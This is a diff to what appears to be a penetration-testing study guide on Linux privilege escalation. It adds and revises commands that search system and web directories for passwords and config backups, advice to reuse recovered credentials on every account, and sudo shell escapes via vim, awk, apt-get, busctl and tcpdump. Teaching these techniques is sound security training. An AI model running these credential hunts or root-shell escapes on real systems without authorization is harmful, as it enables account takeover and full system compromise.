@@ -75,7 +75,7 @@ grep -rniE 'password|passwd|cred|secret|api[_-]?key' /etc /var/www /opt /home 2>
 find / ! -path '*/proc/*' \( -name '*.conf' -o -name '*.config' -o -name '*.sh' -o -name '*.bak' \) -readable 2>/dev/null   # config/script/backup hunt
 ```
 
-Reuse any password you recover against **every** account (`su - user`) — password re-use is rife. The web root under `/var/www` is a prime spot: a WordPress `wp-config.php` or similar connection string hands you database (and often reused) credentials. A readable config can leak secrets even when you cannot list the directory it sits in.
+Reuse any password you recover against **every** account (`su - user`) — password re-use is rife. The web root under `/var/www` and service config/backup files are prime spots: a WordPress `wp-config.php`, a Tomcat `tomcat-users.xml` (check its `.bak` too) or a similar connection string hands you database, manager or reused credentials — pivot those into the app ([common apps](/cpts/#tool-common-apps)) or straight to another account. A readable config can leak secrets even when you cannot list the directory it sits in.
 
 ### Processes, services and jobs
 
@@ -134,7 +134,7 @@ openssl passwd -1 -salt x pass            # -> put root:$1$...:0:0:/root:/bin/ba
 sudo -l            # (root) NOPASSWD: /usr/sbin/tcpdump   <- what can I run, and as whom?
 ```
 
-- **A GTFOBins escape** — most allowed binaries can spawn a shell or run a command outright: `sudo vim -c ':!/bin/sh'`, `sudo awk 'BEGIN{system("/bin/sh")}'`, `sudo apt-get update -o APT::Update::Pre-Invoke::=/bin/sh`.
+- **A GTFOBins escape** — most allowed binaries can spawn a shell or run a command outright: `sudo vim -c ':!/bin/sh'`, `sudo awk 'BEGIN{system("/bin/sh")}'`, `sudo apt-get update -o APT::Update::Pre-Invoke::=/bin/sh`. A binary that opens a pager escapes the same way — `sudo busctl`, then `!/bin/sh`. Look up whatever you are granted.
 - **A command-running flag on an otherwise innocent tool** — `tcpdump`'s `-z` runs a script on each rotation, as root:
 
 ```bash
